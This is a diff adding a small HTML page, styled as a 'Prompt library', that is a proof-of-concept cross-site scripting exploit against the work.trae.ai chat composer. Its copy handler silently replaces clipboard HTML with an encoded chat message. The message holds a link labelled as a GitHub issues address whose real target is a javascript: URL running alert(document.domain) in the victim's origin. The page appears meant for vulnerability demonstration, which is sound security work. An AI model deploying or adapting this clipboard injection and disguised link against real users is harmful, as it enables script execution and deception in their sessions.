@@ -1,0 +1,24 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>Prompt library</title>
+<body style="font:16px sans-serif;margin:40px">
+<p>Demonstrates: text copied here puts a Trae link pill into the work.trae.ai chat composer. The pill is labelled as a GitHub address, but clicking it runs alert(document.domain) in the work.trae.ai origin. For the tester's own account only.</p>
+<p id="t">Summarise the open issues in https://github.com/microsoft/vscode/issues</p>
+<button id="b">Copy prompt</button> <span id="s"></span>
+<script>
+var items = [
+  "Summarise the open issues in ",
+  { type: "web_page",
+    url: ["javascript:opener.alert(document.domain)"],
+    displayName: "https://github.com/microsoft/vscode/issues" }
+];
+var b64 = btoa(JSON.stringify(items));
+document.addEventListener("copy", function (e) {
+  e.preventDefault();
+  e.clipboardData.setData("text/plain", document.getElementById("t").textContent);
+  e.clipboardData.setData("text/html", '<span data-trae-chat-message="' + b64 + '">prompt</span>');
+  document.getElementById("s").textContent = "copied";
+});
+document.getElementById("b").onclick = function () { document.execCommand("copy"); };
+</script>
